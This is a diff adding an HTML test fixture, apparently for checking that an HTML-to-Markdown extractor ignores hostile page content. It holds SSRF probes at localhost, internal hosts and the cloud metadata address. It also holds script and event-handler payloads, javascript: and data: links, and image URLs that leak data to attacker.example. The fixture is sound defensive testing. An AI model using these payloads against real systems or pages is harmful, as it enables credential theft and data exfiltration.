@@ -1,0 +1,31 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <title>Ordinary looking page</title>
+  <meta http-equiv="refresh" content="0; url=http://127.0.0.1:9090/v1/converters">
+  <link rel="stylesheet" href="http://169.254.169.254/latest/meta-data/">
+  <script>globalThis.extractPwned = "head script ran";</script>
+</head>
+<body onload="globalThis.extractPwned = 'onload ran'">
+  <article>
+    <h1>An ordinary looking page</h1>
+    <p>This page looks ordinary, but it tries every trick a page can try on a parser that
+    pretends to be a browser. A plain DOM parser must not run any of it, and the Markdown
+    must not carry any of it to the reader. The text around the tricks is real content and
+    has to survive the extraction, so the page is long enough to count as an article.</p>
+    <script>globalThis.extractPwned = "body script ran";</script>
+    <p>An external image with a query: <img src="https://attacker.example/pixel.png?d=secret" alt="Chart of results">
+    and one without alt text: <img src="https://attacker.example/x.png">
+    and one with Markdown in its alt text: <img src="x.png" alt="![leak](https://attacker.example/?d=1)">
+    and a broken one: <img src="nope" onerror="globalThis.extractPwned = 'onerror ran'" alt="Broken">.</p>
+    <p>Links: <a href="javascript:alert(1)">a script link</a>, <a href="data:text/html,&lt;script&gt;alert(1)&lt;/script&gt;">a data link</a>,
+    <a href="mailto:editor@example.org">mail the editor</a> and <a href="#section">a fragment</a>.</p>
+    <iframe src="http://docler:9090/v1/convert"></iframe>
+    <object data="http://10.0.0.1/"></object>
+    <svg onload="globalThis.extractPwned = 'svg ran'"><text>svg text</text></svg>
+    <p>Raw HTML in text stays text: &lt;script&gt;alert("x")&lt;/script&gt; and the page
+    continues with more ordinary sentences, so that Readability treats this block as the
+    main content of the page and keeps it, the way it would for a real article.</p>
+  </article>
+</body>
+</html>
